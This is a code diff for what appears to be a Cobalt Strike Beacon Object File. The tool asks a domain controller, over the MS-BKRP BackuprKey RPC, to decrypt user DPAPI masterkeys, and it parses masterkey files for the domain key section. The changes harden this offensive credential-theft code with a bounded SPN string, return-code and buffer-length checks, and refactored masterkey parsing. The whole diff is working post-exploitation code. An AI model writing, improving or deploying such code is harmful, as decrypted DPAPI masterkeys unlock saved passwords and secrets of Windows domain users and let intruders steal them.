@@ -119,7 +119,8 @@ static void* bkrp_bind(const wchar_t* server) {
 
     /* Set auth info — negotiate with mutual auth */
     wchar_t spn[256];
-    swprintf(spn, L"ProtectedStorage/%s", server);
+    _snwprintf(spn, 255, L"ProtectedStorage/%s", server);
+    spn[255] = L'\0';
 
     RPC_SECURITY_QOS_BKRP qos;
     memset(&qos, 0, sizeof(qos));
@@ -196,7 +197,7 @@ BOOL bkrp_decrypt_masterkey(const wchar_t* dc_name,
     BOOL success = FALSE;
 
     /* NdrClientCall2 — no SEH in MinGW GCC, just call directly */
-    RPCRT4$NdrClientCall2(
+    void* call_ret = RPCRT4$NdrClientCall2(
         &stub_desc,
         MIDL_ProcFormatString_x64,
         hBind,
@@ -207,7 +208,12 @@ BOOL bkrp_decrypt_masterkey(const wchar_t* dc_name,
         &pcbDataOut,
         dwParams);
 
-    if (ppDataOut) {
+    long hr = (long)(LONG_PTR)call_ret;
+    DWORD cbOut = (DWORD)(ULONG_PTR)pcbDataOut;
+
+    if (hr != 0) {
+        BeaconPrintf(CALLBACK_ERROR, "[BKRP] BackuprKey failed: 0x%08X", hr);
+    } else if (ppDataOut && cbOut >= 68) {
         /*
          * The response is: 4 bytes (version?) + 64 bytes (masterkey)
          * SharpDPAPI:
@@ -219,7 +225,7 @@ BOOL bkrp_decrypt_masterkey(const wchar_t* dc_name,
         *out_key_len = 64;
         success = TRUE;
     } else {
-        BeaconPrintf(CALLBACK_ERROR, "[BKRP] NdrClientCall2 returned NULL data");
+        BeaconPrintf(CALLBACK_ERROR, "[BKRP] NdrClientCall2 returned no data or short buffer");
     }
 
     /* 4. Cleanup */
@@ -232,43 +238,29 @@ BOOL bkrp_decrypt_masterkey(const wchar_t* dc_name,
 /* ============================================================
  * dpapi_get_domain_key — Extract domain key from masterkey blob
  * ============================================================ */
+/* dpapi_get_domain_key — extract the domain key section from a masterkey file
+ * Args: mk_bytes = masterkey file content, mk_len = file size,
+ *       out_dk/out_dk_len = allocated domain key blob (caller frees) */
 BOOL dpapi_get_domain_key(const BYTE* mk_bytes, int mk_len,
                           BYTE** out_dk, int* out_dk_len) {
-    /*
-     * Masterkey file layout:
-     *   offset 0:   header (96 bytes)
-     *   offset 96:  QWORD masterKeyLen
-     *   offset 104: QWORD backupKeyLen
-     *   offset 112: QWORD credHistLen
-     *   offset 120: QWORD domainKeyLen
-     *   then: [masterKey][backupKey][credHist][domainKey]
-     */
-    if (!mk_bytes || mk_len < 128 || !out_dk || !out_dk_len) {
+    BYTE* mk = NULL;
+    BYTE* bk = NULL;
+    int mkl = 0, bkl = 0;
+    GUID guid;
+
+    if (!out_dk || !out_dk_len) return FALSE;
+    *out_dk = NULL;
+    *out_dk_len = 0;
+
+    if (!parse_masterkey_file(mk_bytes, mk_len, &mk, &mkl, &bk, &bkl,
+                              out_dk, out_dk_len, &guid)) {
         return FALSE;
     }
 
-    int offset = 96;
+    if (mk) intFree(mk);
+    if (bk) intFree(bk);
 
-    UINT64 masterKeyLen = *(UINT64*)(mk_bytes + offset); offset += 8;
-    UINT64 backupKeyLen = *(UINT64*)(mk_bytes + offset); offset += 8;
-    UINT64 credHistLen  = *(UINT64*)(mk_bytes + offset); offset += 8;
-    UINT64 domainKeyLen = *(UINT64*)(mk_bytes + offset); offset += 8;
-
-    /* Skip past masterkey + backupkey + credhist */
-    offset += (int)(masterKeyLen + backupKeyLen + credHistLen);
-
-    if (domainKeyLen == 0 || offset + (int)domainKeyLen > mk_len) {
-        return FALSE;
-    }
-
-    BYTE* dk = (BYTE*)intAlloc((int)domainKeyLen);
-    if (!dk) return FALSE;
-
-    memcpy(dk, mk_bytes + offset, (int)domainKeyLen);
-    *out_dk = dk;
-    *out_dk_len = (int)domainKeyLen;
-
-    return TRUE;
+    return (*out_dk != NULL && *out_dk_len > 0);
 }
 
 /* ============================================================
